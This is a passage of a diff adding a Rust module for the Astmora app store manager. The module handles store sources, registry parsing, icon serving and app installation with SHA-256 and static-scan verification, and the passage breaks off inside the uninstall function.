@@ -1,0 +1,1502 @@
+//! Independent Astmora App Store Manager (`astmora-apps`, `APP.yaml` v1, `_ai/apps/<id>/`).
+//!
+//! Completely decoupled from the Capabilities/Plugins Market (`astmora-plugins`):
+//! - Own config key: `ASTMORA_APP_STORE_SOURCES_JSON`
+//! - Own cache root: `<caps_root>/.app-store-cache`
+//! - Own install root: `<caps_root>/apps/<id>/` (with `.app-store-meta.json`)
+//! - Own `schema_version: 1` `registry.json` with top-level `apps` map
+//! - Shares only pure low-level Zero-Trust primitives (`static_scan_pack`, `compute_tree_sha256`,
+//!   copy budgets, atomic staging, hardened git sync).
+
+use std::{
+    collections::BTreeMap,
+    path::{Path, PathBuf},
+    time::Duration,
+};
+
+use chrono::Utc;
+use serde::{Deserialize, Serialize};
+use serde_json::{json, Value};
+
+use crate::{
+    capability::{compute_tree_sha256, static_scan_pack},
+    config::{ConfigStore, UpsertConfigItem},
+    domain::{atomic_write_bytes, atomic_write_json, validate_id},
+    plugins::{
+        market::{
+            apply_source_error, compare_version_keys, copy_dir_filtered,
+            is_writable_local_market_dir, read_bounded_file_to_string, read_bounded_http_bytes,
+            remove_dir_transactionally, run_git_sync, safe_rel_path, user_message_for,
+            validate_git_branch, validate_market_location, validate_publish_version,
+            MarketErrorCode, MarketSyncError, ScopedDirGuard,
+        },
+        protocol::{AddMarketSourceRequest, PluginMarketSource},
+        skill_plugins::MarketInstalledMeta,
+    },
+    runtime::Runtime,
+};
+
+pub const CONFIG_KEY_APP_STORE_SOURCES_JSON: &str = "ASTMORA_APP_STORE_SOURCES_JSON";
+pub const APP_STORE_META_FILENAME: &str = ".app-store-meta.json";
+const MAX_REGISTRY_BYTES: usize = 4 * 1024 * 1024;
+const INTERNAL_KERNEL_IDS: &[&str] = &["session-compact", "wecom-aibot"];
+
+#[derive(Clone, Debug, Serialize, Deserialize)]
+pub struct AppStoreItem {
+    pub id: String,
+    pub source_id: String,
+    pub source_name: String,
+    pub name: String,
+    pub version: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub icon: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub icon_url: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub accent_color: Option<String>,
+    pub category: String,
+    #[serde(default)]
+    pub tags: Vec<String>,
+    #[serde(default)]
+    pub description: String,
+    #[serde(default)]
+    pub license: String,
+    #[serde(default)]
+    pub has_native_ui: bool,
+    #[serde(default)]
+    pub has_agent_bridge: bool,
+    #[serde(default)]
+    pub has_config_schema: bool,
+    #[serde(default)]
+    pub runtime_kind: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub tree_sha256: Option<String>,
+    #[serde(default)]
+    pub installed: bool,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub installed_version: Option<String>,
+    /// `"apps"` when installed under `_ai/apps/<id>/`, `"plugins"` when still under legacy `_ai/plugins/<id>/`.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub installed_root: Option<String>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub available_versions: Vec<String>,
+}
+
+#[derive(Clone, Debug, Serialize, Deserialize)]
+pub struct AppStoreResponse {
+    pub sources: Vec<PluginMarketSource>,
+    pub apps: Vec<AppStoreItem>,
+}
+
+#[derive(Clone, Debug, Default, Deserialize)]
+pub struct InstallAppStoreRequest {
+    #[serde(default)]
+    pub source_id: Option<String>,
+    pub id: String,
+    #[serde(default)]
+    pub version: Option<String>,
+}
+
+#[derive(Clone, Debug, Default, Deserialize)]
+pub struct UninstallAppStoreRequest {
+    pub id: String,
+}
+
+#[derive(Clone, Debug, Default, Deserialize)]
+pub struct PublishAppStoreRequest {
+    pub id: String,
+    #[serde(default)]
+    pub source_id: Option<String>,
+    #[serde(default)]
+    pub version: Option<String>,
+}
+
+#[derive(Clone, Debug, Serialize, Deserialize)]
+pub struct PublishAppStoreResult {
+    pub id: String,
+    pub name: String,
+    pub version: String,
+    pub source_id: String,
+    pub source_name: String,
+    pub tree_sha256: String,
+    pub store_path: String,
+    pub manifest_file: String,
+}
+
+#[derive(Clone, Debug, Deserialize)]
+struct AppRegistryFile {
+    #[serde(default = "default_app_registry_schema")]
+    schema_version: u32,
+    #[serde(default)]
+    apps: BTreeMap<String, AppRegistryEntry>,
+}
+
+fn default_app_registry_schema() -> u32 {
+    1
+}
+
+#[derive(Clone, Debug, Deserialize)]
+struct AppRegistryVersionEntry {
+    #[allow(dead_code)]
+    #[serde(default)]
+    git_tag: Option<String>,
+    path: String,
+    #[serde(default)]
+    tree_sha256: Option<String>,
+    #[allow(dead_code)]
+    #[serde(default)]
+    min_core_version: Option<String>,
+}
+
+#[derive(Clone, Debug, Deserialize)]
+struct AppRegistryEntry {
+    #[serde(default)]
+    name: String,
+    #[serde(default = "default_version_one")]
+    latest: String,
+    #[serde(default)]
+    icon: Option<String>,
+    #[serde(default)]
+    icon_file: Option<String>,
+    #[serde(default)]
+    accent_color: Option<String>,
+    #[serde(default = "default_category")]
+    category: String,
+    #[serde(default)]
+    tags: Vec<String>,
+    #[serde(default)]
+    description: String,
+    #[serde(default = "default_license")]
+    license: String,
+    #[serde(default)]
+    has_native_ui: bool,
+    #[serde(default)]
+    has_agent_bridge: bool,
+    #[serde(default)]
+    has_config_schema: bool,
+    #[serde(default)]
+    runtime_kind: String,
+    #[serde(default)]
+    versions: BTreeMap<String, AppRegistryVersionEntry>,
+}
+
+fn default_version_one() -> String {
+    "1.0.0".to_owned()
+}
+
+fn default_category() -> String {
+    "engineering".to_owned()
+}
+
+fn default_license() -> String {
+    "Apache-2.0".to_owned()
+}
+
+#[derive(Clone, Debug)]
+struct LoadedAppStoreSource {
+    meta: PluginMarketSource,
+    local_root: Option<PathBuf>,
+    registry: Option<AppRegistryFile>,
+}
+
+fn parse_app_registry_bytes(raw: &[u8]) -> Result<AppRegistryFile, String> {
+    let reg: AppRegistryFile =
+        serde_json::from_slice(raw).map_err(|e| format!("解析应用商店 registry.json 失败: {e}"))?;
+    if reg.schema_version != 1 {
+        return Err(format!(
+            "不支持的应用商店 schema_version={}（仅支持 1）",
+            reg.schema_version
+        ));
+    }
+    Ok(reg)
+}
+
+fn sorted_app_version_keys(versions: &BTreeMap<String, AppRegistryVersionEntry>) -> Vec<String> {
+    let mut keys: Vec<String> = versions.keys().cloned().collect();
+    keys.sort_by(|a, b| compare_version_keys(a, b));
+    keys
+}
+
+fn resolve_app_version_entry<'a>(
+    app_id: &str,
+    latest: &str,
+    versions: &'a BTreeMap<String, AppRegistryVersionEntry>,
+    requested: Option<&str>,
+) -> Result<(&'a AppRegistryVersionEntry, String), String> {
+    let wanted = requested.map(str::trim).filter(|s| !s.is_empty());
+    let version = match wanted {
+        Some(v) => v.to_owned(),
+        None => latest.to_owned(),
+    };
+    let ver_entry = versions.get(&version).ok_or_else(|| {
+        let known = sorted_app_version_keys(versions).join(", ");
+        format!("应用 `{app_id}` 不存在版本 `{version}`（可用版本: {known}）")
+    })?;
+    Ok((ver_entry, version))
+}
+
+fn replace_app_dir_atomically(
+    stage_src: &Path,
+    dest_dir: &Path,
+    meta: &MarketInstalledMeta,
+) -> Result<(), String> {
+    let parent = dest_dir
+        .parent()
+        .ok_or_else(|| format!("无法解析目标目录父路径: {}", dest_dir.display()))?;
+    std::fs::create_dir_all(parent)
+        .map_err(|e| format!("创建目标父目录失败 `{}`: {e}", parent.display()))?;
+    let name = dest_dir
+        .file_name()
+        .and_then(|n| n.to_str())
+        .ok_or_else(|| format!("非法目标目录名: {}", dest_dir.display()))?;
+    let uid = uuid::Uuid::new_v4().simple().to_string();
+    let tmp_dir = parent.join(format!(".tmp-{name}-{uid}"));
+    let bak_dir = parent.join(format!(".bak-{name}-{uid}"));
+    let mut guard = ScopedDirGuard {
+        path: tmp_dir.clone(),
+        armed: true,
+    };
+
+    copy_dir_filtered(stage_src, &tmp_dir)?;
+    atomic_write_json(&tmp_dir.join(APP_STORE_META_FILENAME), meta)
+        .map_err(|e| format!("写入应用商店安装元数据失败: {e}"))?;
+
+    let had_dest = dest_dir.exists();
+    if had_dest {
+        std::fs::rename(dest_dir, &bak_dir)
+            .map_err(|e| format!("备份旧版本应用目录失败 `{}`: {e}", dest_dir.display()))?;
+    }
+    if let Err(e) = std::fs::rename(&tmp_dir, dest_dir) {
+        if had_dest {
+            let _ = std::fs::rename(&bak_dir, dest_dir);
+        }
+        return Err(format!("替换应用目录失败 `{}`: {e}", dest_dir.display()));
+    }
+    guard.armed = false;
+    if had_dest {
+        let _ = std::fs::remove_dir_all(&bak_dir);
+    }
+    Ok(())
+}
+
+fn detect_default_official_app_store_location(cap_root: &Path, data_dir: &Path) -> String {
+    if let Ok(env_url) = std::env::var("ASTMORA_APPS_REPO_URL") {
+        let trimmed = env_url.trim();
+        if !trimmed.is_empty() {
+            return trimmed.to_owned();
+        }
+    }
+    let mut candidates = Vec::new();
+    if let Some(astmora_home) = data_dir.parent() {
+        candidates.push(astmora_home.join("astmora-apps"));
+    }
+    candidates.extend([
+        cap_root.join("../astmora-apps"),
+        cap_root.join("../../astmora-apps"),
+        cap_root.join("../../.astmora/astmora-apps"),
+        PathBuf::from("astmora-apps"),
+        PathBuf::from("../astmora-apps"),
+        PathBuf::from("../../astmora-apps"),
+    ]);
+    for candidate in candidates {
+        if candidate.join("registry.json").is_file() {
+            if let Ok(canon) = std::fs::canonicalize(&candidate) {
+                return canon.to_string_lossy().to_string();
+            }
+            return candidate.to_string_lossy().to_string();
+        }
+    }
+    "https://github.com/astmora/astmora-apps".to_owned()
+}
+
+/// Converts a legacy `PLUGIN.yaml` JSON object into a canonical `APP.yaml` (`schema_version: 1`)
+/// document when publishing an existing app that hasn't been manually migrated yet.
+fn convert_plugin_yaml_to_app_yaml_obj(
+    plugin_obj: &serde_json::Map<String, Value>,
+    app_id: &str,
+    has_skill_md: bool,
+) -> serde_json::Map<String, Value> {
+    let mut out = serde_json::Map::new();
+    out.insert(
+        "schema_version".to_owned(),
+        json!(astmora_app_spec::APP_MANIFEST_SCHEMA_VERSION),
+    );
+    out.insert(
+        "id".to_owned(),
+        plugin_obj
+            .get("id")
+            .cloned()
+            .unwrap_or_else(|| json!(app_id)),
+    );
+    for key in [
+        "name",
+        "version",
+        "category",
+        "tags",
+        "license",
+        "authors",
+        "icon",
+        "description",
+        "homepage",
+    ] {
+        if let Some(val) = plugin_obj.get(key) {
+            if !val.is_null() {
+                out.insert(key.to_owned(), val.clone());
+            }
+        }
+    }
+    if let Some(ui) = plugin_obj.get("ui").or_else(|| plugin_obj.get("nav_entry")) {
+        if !ui.is_null() {
+            out.insert("ui".to_owned(), ui.clone());
+        }
+    }
+    for key in ["contributes", "runtime"] {
+        if let Some(val) = plugin_obj.get(key) {
+            if !val.is_null() {
+                out.insert(key.to_owned(), val.clone());
+            }
+        }
+    }
+    let mut agent = plugin_obj
+        .get("agent")
+        .and_then(|v| v.as_object())
+        .cloned()
+        .unwrap_or_default();
+    if has_skill_md && !agent.contains_key("guide") {
+        agent.insert("guide".to_owned(), json!("SKILL.md"));
+    }
+    if let Some(rt) = plugin_obj.get("required_tools").and_then(|v| v.as_array()) {
+        if !rt.is_empty() && !agent.contains_key("required_tools") {
+            agent.insert("required_tools".to_owned(), Value::Array(rt.clone()));
+        }
+    }
+    if let Some(ms) = plugin_obj.get("mcp_servers").and_then(|v| v.as_array()) {
+        if !ms.is_empty() && !agent.contains_key("mcp_servers") {
+            agent.insert("mcp_servers".to_owned(), Value::Array(ms.clone()));
+        }
+    }
+    if !agent.is_empty() {
+        out.insert("agent".to_owned(), Value::Object(agent));
+    }
+    for key in ["permissions", "config_schema", "depends_on", "compatibility"] {
+        if let Some(val) = plugin_obj.get(key) {
+            if !val.is_null() {
+                out.insert(key.to_owned(), val.clone());
+            }
+        }
+    }
+    out
+}
+
+#[derive(Clone)]
+pub struct AppStoreManager {
+    config: ConfigStore,
+    runtime: Runtime,
+    http: reqwest::Client,
+}
+
+impl AppStoreManager {
+    pub fn new(config: ConfigStore, runtime: Runtime) -> Self {
+        let http = reqwest::Client::builder()
+            .timeout(Duration::from_secs(12))
+            .build()
+            .unwrap_or_default();
+        Self {
+            config,
+            runtime,
+            http,
+        }
+    }
+
+    fn cache_root(&self) -> PathBuf {
+        self.runtime.capabilities().root().join(".app-store-cache")
+    }
+
+    fn official_source(&self) -> PluginMarketSource {
+        let cap_root = self.runtime.capabilities().root();
+        let data_dir = self.runtime.agents().paths().data_dir();
+        let location = detect_default_official_app_store_location(cap_root, data_dir);
+        let writable = is_writable_local_market_dir(&location);
+        PluginMarketSource {
+            id: "official".to_owned(),
+            name: "Astmora 官方应用商店".to_owned(),
+            location,
+            branch: "main".to_owned(),
+            builtin: true,
+            writable,
+            last_synced_at: None,
+            last_error: None,
+            last_error_code: None,
+        }
+    }
+
+    pub fn load_sources(&self) -> Vec<PluginMarketSource> {
+        let mut sources = vec![self.official_source()];
+        let Ok((views, _)) = self.config.list_views(None) else {
+            return sources;
+        };
+        let Some(item) = views
+            .into_iter()
+            .find(|v| v.key == CONFIG_KEY_APP_STORE_SOURCES_JSON)
+        else {
+            return sources;
+        };
+        if !item.enabled || item.value.trim().is_empty() {
+            return sources;
+        }
+        if let Ok(saved) = serde_json::from_str::<Vec<PluginMarketSource>>(&item.value) {
+            for mut s in saved {
+                if s.id == "official" {
+                    sources[0].last_synced_at =
+                        s.last_synced_at.or(sources[0].last_synced_at.clone());
+                    sources[0].last_error = s.last_error;
+                    sources[0].last_error_code = s.last_error_code;
+                } else {
+                    s.writable = is_writable_local_market_dir(&s.location);
+                    sources.push(s);
+                }
+            }
+        }
+        for s in &mut sources {
+            s.writable = is_writable_local_market_dir(&s.location);
+        }
+        sources
+    }
+
+    fn save_sources(&self, sources: &[PluginMarketSource]) -> Result<(), String> {
+        let json_str =
+            serde_json::to_string(sources).map_err(|e| format!("序列化应用商店源失败: {e}"))?;
+        self.config
+            .upsert_item(UpsertConfigItem {
+                key: CONFIG_KEY_APP_STORE_SOURCES_JSON.to_owned(),
+                value: json_str,
+                category: Some("runtime".to_owned()),
+                description: Some("Astmora 独立应用商店源清单".to_owned()),
+                is_secret: Some(false),
+                inject_env: Some(false),
+                enabled: Some(true),
+                preserve_secret_if_empty: false,
+            })
+            .map_err(|e| format!("保存应用商店源失败: {e}"))?;
+        Ok(())
+    }
+
+    pub fn add_source(
+        &self,
+        req: AddMarketSourceRequest,
+    ) -> Result<Vec<PluginMarketSource>, String> {
+        let id = req.id.trim().to_owned();
+        validate_id(&id).map_err(|e| format!("无效商店源 ID: {e}"))?;
+        if id == "official" {
+            return Err("`official` 为内置官方应用商店源，请使用其他 ID 添加自定义源".to_owned());
+        }
+        let location = validate_market_location(req.location.trim())?;
+        let name = req
+            .name
+            .as_deref()
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .unwrap_or(&id)
+            .to_owned();
+        let branch = validate_git_branch(
+            req.branch
+                .as_deref()
+                .map(str::trim)
+                .filter(|s| !s.is_empty())
+                .unwrap_or("main"),
+        )?;
+        let writable = is_writable_local_market_dir(&location);
+
+        let mut sources = self.load_sources();
+        if let Some(existing) = sources.iter_mut().find(|s| s.id == id) {
+            existing.name = name;
+            existing.location = location;
+            existing.branch = branch;
+            existing.writable = writable;
+            existing.last_error = None;
+            existing.last_error_code = None;
+        } else {
+            sources.push(PluginMarketSource {
+                id,
+                name,
+                location,
+                branch,
+                builtin: false,
+                writable,
+                last_synced_at: None,
+                last_error: None,
+                last_error_code: None,
+            });
+        }
+        self.save_sources(&sources)?;
+        Ok(sources)
+    }
+
+    pub fn remove_source(&self, id: &str) -> Result<Vec<PluginMarketSource>, String> {
+        validate_id(id).map_err(|e| format!("无效商店源 ID: {e}"))?;
+        if id == "official" {
+            return Err("官方默认应用商店源不可移除".to_owned());
+        }
+        let mut sources = self.load_sources();
+        let before = sources.len();
+        sources.retain(|s| s.id != id);
+        if sources.len() == before {
+            return Err(format!("未找到商店源 `{id}`"));
+        }
+        let cache_dir = self.cache_root().join(id);
+        if cache_dir.is_dir() {
+            let _ = std::fs::remove_dir_all(&cache_dir);
+        }
+        self.save_sources(&sources)?;
+        Ok(sources)
+    }
+
+    async fn read_source_registry(
+        &self,
+        mut src: PluginMarketSource,
+        force_sync: bool,
+    ) -> LoadedAppStoreSource {
+        let local_path = PathBuf::from(&src.location);
+        if local_path.is_dir() {
+            let reg_path = local_path.join("registry.json");
+            match read_bounded_file_to_string(&reg_path, MAX_REGISTRY_BYTES)
+                .and_then(|raw| parse_app_registry_bytes(raw.as_bytes()))
+            {
+                Ok(reg) => {
+                    src.last_error = None;
+                    src.last_error_code = None;
+                    if src.last_synced_at.is_none() || force_sync {
+                        src.last_synced_at = Some(Utc::now().to_rfc3339());
+                    }
+                    return LoadedAppStoreSource {
+                        meta: src,
+                        local_root: Some(local_path),
+                        registry: Some(reg),
+                    };
+                }
+                Err(e) => {
+                    apply_source_error(
+                        &mut src,
+                        MarketSyncError::new(
+                            MarketErrorCode::Parse,
+                            user_message_for(MarketErrorCode::Parse),
+                            e,
+                        ),
+                    );
+                    return LoadedAppStoreSource {
+                        meta: src,
+                        local_root: Some(local_path),
+                        registry: None,
+                    };
+                }
+            }
+        }
+
+        if (src.location.starts_with("http://") || src.location.starts_with("https://"))
+            && !src.location.ends_with(".git")
+        {
+            let base = src.location.trim_end_matches('/');
+            let reg_url = if base.ends_with("registry.json") {
+                base.to_owned()
+            } else {
+                format!("{base}/registry.json")
+            };
+            if let Ok(resp) = self.http.get(&reg_url).send().await {
+                if resp.status().is_success() {
+                    match read_bounded_http_bytes(resp, MAX_REGISTRY_BYTES)
+                        .await
+                        .and_then(|raw| parse_app_registry_bytes(&raw))
+                    {
+                        Ok(reg) => {
+                            src.last_error = None;
+                            src.last_error_code = None;
+                            src.last_synced_at = Some(Utc::now().to_rfc3339());
+                            return LoadedAppStoreSource {
+                                meta: src,
+                                local_root: None,
+                                registry: Some(reg),
+                            };
+                        }
+                        Err(e) => {
+                            apply_source_error(
+                                &mut src,
+                                MarketSyncError::new(
+                                    MarketErrorCode::Parse,
+                                    user_message_for(MarketErrorCode::Parse),
+                                    e,
+                                ),
+                            );
+                        }
+                    }
+                }
+            }
+        }
+
+        let cache_dir = self.cache_root().join(&src.id);
+        if force_sync {
+            if let Err(err) = run_git_sync(&src.location, &src.branch, &cache_dir).await {
+                apply_source_error(&mut src, err);
+                return LoadedAppStoreSource {
+                    meta: src,
+                    local_root: None,
+                    registry: None,
+                };
+            }
+        }
+
+        if cache_dir.join("registry.json").is_file() {
+            let reg_path = cache_dir.join("registry.json");
+            match read_bounded_file_to_string(&reg_path, MAX_REGISTRY_BYTES)
+                .and_then(|raw| parse_app_registry_bytes(raw.as_bytes()))
+            {
+                Ok(reg) => {
+                    src.last_error = None;
+                    src.last_error_code = None;
+                    if src.last_synced_at.is_none() || force_sync {
+                        src.last_synced_at = Some(Utc::now().to_rfc3339());
+                    }
+                    return LoadedAppStoreSource {
+                        meta: src,
+                        local_root: Some(cache_dir),
+                        registry: Some(reg),
+                    };
+                }
+                Err(e) => {
+                    apply_source_error(
+                        &mut src,
+                        MarketSyncError::new(
+                            MarketErrorCode::Parse,
+                            user_message_for(MarketErrorCode::Parse),
+                            format!("解析缓存应用索引失败: {e}"),
+                        ),
+                    );
+                }
+            }
+        } else if src.last_error.is_none() {
+            src.last_error = Some(user_message_for(MarketErrorCode::NotSynced).to_owned());
+            src.last_error_code = Some(MarketErrorCode::NotSynced.as_str().to_owned());
+        }
+
+        LoadedAppStoreSource {
+            meta: src,
+            local_root: None,
+            registry: None,
+        }
+    }
+
+    pub async fn sync_sources(&self) -> AppStoreResponse {
+        let sources = self.load_sources();
+        let mut loaded = Vec::with_capacity(sources.len());
+        let mut updated_meta = Vec::with_capacity(sources.len());
+        for src in sources {
+            let item = self.read_source_registry(src, true).await;
+            updated_meta.push(item.meta.clone());
+            loaded.push(item);
+        }
+        let _ = self.save_sources(&updated_meta);
+        self.build_store_response(loaded)
+    }
+
+    pub async fn list_store(&self) -> AppStoreResponse {
+        let sources = self.load_sources();
+        let mut loaded = Vec::with_capacity(sources.len());
+        for src in sources {
+            loaded.push(self.read_source_registry(src, false).await);
+        }
+        self.build_store_response(loaded)
+    }
+
+    fn detect_installed_app_info(&self, app_id: &str) -> Option<(Option<String>, String)> {
+        let caps = self.runtime.capabilities();
+        // 1. Primary: `<root>/apps/<id>/APP.yaml`
+        for root in caps.all_roots() {
+            let dir = root.join("apps").join(app_id);
+            let app_yaml = dir.join(astmora_app_spec::APP_MANIFEST_FILENAME);
+            if app_yaml.is_file() {
+                let ver = std::fs::read_to_string(&app_yaml)
+                    .ok()
+                    .and_then(|raw| serde_yaml_ng::from_str::<Value>(&raw).ok())
+                    .and_then(|v| v.get("version").and_then(|x| x.as_str()).map(str::to_owned));
+                return Some((ver, "apps".to_owned()));
+            }
+        }
+        // 2. Legacy compatibility: `<root>/plugins/<id>/PLUGIN.yaml`
+        for root in caps.all_roots() {
+            let dir = root.join("plugins").join(app_id);
+            let plugin_yaml = dir.join("PLUGIN.yaml");
+            if plugin_yaml.is_file() {
+                let ver = std::fs::read_to_string(&plugin_yaml)
+                    .ok()
+                    .and_then(|raw| serde_yaml_ng::from_str::<Value>(&raw).ok())
+                    .and_then(|v| v.get("version").and_then(|x| x.as_str()).map(str::to_owned));
+                return Some((ver, "plugins".to_owned()));
+            }
+        }
+        None
+    }
+
+    fn build_store_response(&self, loaded: Vec<LoadedAppStoreSource>) -> AppStoreResponse {
+        let mut sources = Vec::with_capacity(loaded.len());
+        let mut apps = Vec::new();
+
+        for src in loaded {
+            let source_id = src.meta.id.clone();
+            let source_name = src.meta.name.clone();
+            sources.push(src.meta);
+            let Some(reg) = src.registry else {
+                continue;
+            };
+
+            for (id, entry) in reg.apps {
+                let ver = entry.versions.get(&entry.latest);
+                let installed_info = self.detect_installed_app_info(&id);
+                let available_versions = sorted_app_version_keys(&entry.versions);
+                apps.push(AppStoreItem {
+                    id: id.clone(),
+                    source_id: source_id.clone(),
+                    source_name: source_name.clone(),
+                    name: if entry.name.trim().is_empty() {
+                        id.clone()
+                    } else {
+                        entry.name
+                    },
+                    version: entry.latest,
+                    icon: entry.icon.filter(|s| !s.trim().is_empty()),
+                    icon_url: entry
+                        .icon_file
+                        .as_deref()
+                        .map(str::trim)
+                        .filter(|s| !s.is_empty())
+                        .map(|_| format!("/api/apps/store/icon/{source_id}/{id}")),
+                    accent_color: entry.accent_color.filter(|s| !s.trim().is_empty()),
+                    category: entry.category,
+                    tags: entry.tags,
+                    description: entry.description,
+                    license: entry.license,
+                    has_native_ui: entry.has_native_ui,
+                    has_agent_bridge: entry.has_agent_bridge,
+                    has_config_schema: entry.has_config_schema,
+                    runtime_kind: entry.runtime_kind,
+                    tree_sha256: ver.and_then(|v| v.tree_sha256.clone()),
+                    installed: installed_info.is_some(),
+                    installed_version: installed_info.as_ref().and_then(|(v, _)| v.clone()),
+                    installed_root: installed_info.map(|(_, r)| r),
+                    available_versions,
+                });
+            }
+        }
+
+        apps.sort_by(|a, b| a.id.cmp(&b.id));
+        AppStoreResponse { sources, apps }
+    }
+
+    async fn resolve_local_source_for_install(
+        &self,
+        source_id: Option<&str>,
+    ) -> Result<(PluginMarketSource, PathBuf, AppRegistryFile), String> {
+        let sources = self.load_sources();
+        let target_id = source_id.map(str::trim).filter(|s| !s.is_empty());
+        let chosen = match target_id {
+            Some(id) => sources
+                .into_iter()
+                .find(|s| s.id == id)
+                .ok_or_else(|| format!("未找到应用商店源 `{id}`"))?,
+            None => sources
+                .into_iter()
+                .next()
+                .ok_or_else(|| "未配置任何应用商店源".to_owned())?,
+        };
+        let mut loaded = self.read_source_registry(chosen.clone(), false).await;
+        if loaded.local_root.is_none() || loaded.registry.is_none() {
+            loaded = self.read_source_registry(chosen, true).await;
+        }
+        let local_root = loaded.local_root.ok_or_else(|| {
+            loaded
+                .meta
+                .last_error
+                .clone()
+                .unwrap_or_else(|| "应用商店本地文件未就绪".to_owned())
+        })?;
+        let registry = loaded.registry.ok_or_else(|| {
+            loaded
+                .meta
+                .last_error
+                .clone()
+                .unwrap_or_else(|| "无法读取应用商店 registry.json".to_owned())
+        })?;
+        Ok((loaded.meta, local_root, registry))
+    }
+
+    /// Safely reads a bundled icon file (`ui/icon.svg` / `ui/icon.png` / `ui/icon.webp`)
+    /// from an App Store source for preview in the App Store UI.
+    pub async fn read_store_app_icon(
+        &self,
+        source_id: &str,
+        app_id: &str,
+    ) -> Result<(Vec<u8>, &'static str), String> {
+        validate_id(source_id).map_err(|e| format!("无效商店源 ID: {e}"))?;
+        validate_id(app_id).map_err(|e| format!("无效应用 ID: {e}"))?;
+        let (_meta, repo_root, registry) =
+            self.resolve_local_source_for_install(Some(source_id)).await?;
+        let entry = registry
+            .apps
+            .get(app_id)
+            .ok_or_else(|| format!("未找到商店应用 `{app_id}`"))?;
+        let (ver_entry, _) =
+            resolve_app_version_entry(app_id, &entry.latest, &entry.versions, None)?;
+        let app_dir = safe_rel_path(&repo_root, &ver_entry.path)?;
+
+        let rel_icon = entry
+            .icon_file
+            .as_deref()
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .map(str::to_owned)
+            .or_else(|| {
+                ["ui/icon.svg", "icon.svg", "ui/icon.png", "icon.png", "ui/icon.webp"]
+                    .into_iter()
+                    .find(|cand| app_dir.join(cand).is_file())
+                    .map(str::to_owned)
+            })
+            .ok_or_else(|| format!("商店应用 `{app_id}` 未提供图标文件"))?;
+
+        let icon_path = safe_rel_path(&app_dir, &rel_icon)?;
+        let meta = std::fs::symlink_metadata(&icon_path)
+            .map_err(|e| format!("读取图标元数据失败: {e}"))?;
+        if meta.file_type().is_symlink() || !meta.is_file() || meta.len() > 512 * 1024 {
+            return Err("图标文件无效或超过 512KB 上限".to_owned());
+        }
+        let bytes = std::fs::read(&icon_path).map_err(|e| format!("读取图标失败: {e}"))?;
+        let lower = rel_icon.to_ascii_lowercase();
+        let mime = if lower.ends_with(".svg") {
+            "image/svg+xml; charset=utf-8"
+        } else if lower.ends_with(".png") {
+            "image/png"
+        } else if lower.ends_with(".webp") {
+            "image/webp"
+        } else if lower.ends_with(".ico") {
+            "image/x-icon"
+        } else {
+            return Err("不支持的应用图标格式".to_owned());
+        };
+        Ok((bytes, mime))
+    }
+
+    /// Installs or upgrades/rolls back an App from the App Store into `_ai/apps/<id>/`
+    /// after SHA-256 verification and Zero-Trust `static_scan_pack`.
+    pub async fn install_app(
+        &self,
+        source_id: Option<&str>,
+        app_id: &str,
+        version: Option<&str>,
+    ) -> Result<String, String> {
+        validate_id(app_id).map_err(|e| format!("无效应用 ID: {e}"))?;
+        let (source_meta, repo_root, registry) =
+            self.resolve_local_source_for_install(source_id).await?;
+        let entry = registry
+            .apps
+            .get(app_id)
+            .ok_or_else(|| format!("应用商店源 `{}` 中未找到应用 `{app_id}`", source_meta.id))?;
+        let (ver_entry, version) =
+            resolve_app_version_entry(app_id, &entry.latest, &entry.versions, version)?;
+
+        let src_dir = safe_rel_path(&repo_root, &ver_entry.path)?;
+        let stage = tempfile::tempdir().map_err(|e| format!("创建临时校验目录失败: {e}"))?;
+        copy_dir_filtered(&src_dir, stage.path())?;
+
+        if let Some(expected_sha) = ver_entry.tree_sha256.as_deref() {
+            let actual_sha = compute_tree_sha256(stage.path())
+                .map_err(|e| format!("计算应用 SHA-256 失败: {e}"))?;
+            if actual_sha != expected_sha {
+                return Err(format!(
+                    "应用 `{app_id}` SHA-256 校验失败: 期望 {expected_sha}, 实际 {actual_sha}"
+                ));
+            }
+        }
+
+        let scan =
+            static_scan_pack(stage.path()).map_err(|e| format!("执行应用安全扫描失败: {e}"))?;
+        if scan.blocked || !scan.passed {
+            let reasons: Vec<String> = scan
+                .findings
+                .into_iter()
+                .map(|f| format!("[{}] {}", f.rule, f.detail))
+                .collect();
+            return Err(format!(
+                "应用 `{app_id}` 未通过零信任安全检查: {}",
+                reasons.join("; ")
+            ));
+        }
+
+        let dest_dir = self.runtime.capabilities().apps_dir().join(app_id);
+        let meta = MarketInstalledMeta {
+            source_id: source_meta.id,
+            source_name: source_meta.name,
+            version: version.clone(),
+            tree_sha256: ver_entry.tree_sha256.clone(),
+            installed_at: Utc::now().to_rfc3339(),
+        };
+        replace_app_dir_atomically(stage.path(), &dest_dir, &meta)?;
+
+        // Clean up a superseded legacy market copy under `_ai/plugins/<id>/` ONLY if it was
+        // installed by the old plugin market (has `.market-meta.json`), preserving all data dirs.
+        let legacy_dir = self.runtime.capabilities().plugins_dir().join(app_id);
+        if legacy_dir.is_dir() && legacy_dir.join(".market-meta.json").is_file() {
+            let _ = remove_dir_transactionally(&legacy_dir);
+        }
+
+        Ok(version)
+    }
+
+    /// Uninstalls a store-installed Workbench App from `_ai/apps/<id>/` (or legacy `_ai/plugins/<id>/`).
+    pub async fn uninstall_app(&self, app_id: &str) -> Result<(), String> {
+        validate_id(app_id).map_err(|e| format!("无效应用 ID: {e}"))?;
+        if INTERNAL_KERNEL_IDS.contains(&app_id) {
+            return Err(format!("`{app_id}` 为系统内置组件，不可卸载"));
+        }
+
+        let caps = self.runtime.capabilities();
+        let app_dir = caps.apps_dir().join(app_id);
+        if app_dir.is_dir() {
+            let store_installed = app_dir.join(APP_STORE_META_FILENAME).is_file()
+                || app_dir.join(".market-meta.json").is_file();
+            if !store_installed {
+                return Err(format!(
+                    "应用 `{app_id}` 不是从应用商店安装的，请使用删除自建应用"
+                ));
+            }
+            remove_dir_transactionally(&app_dir)?;
+            return Ok(());
+        }
+
+        let legacy_dir = caps.plugins_dir().join(app_id);
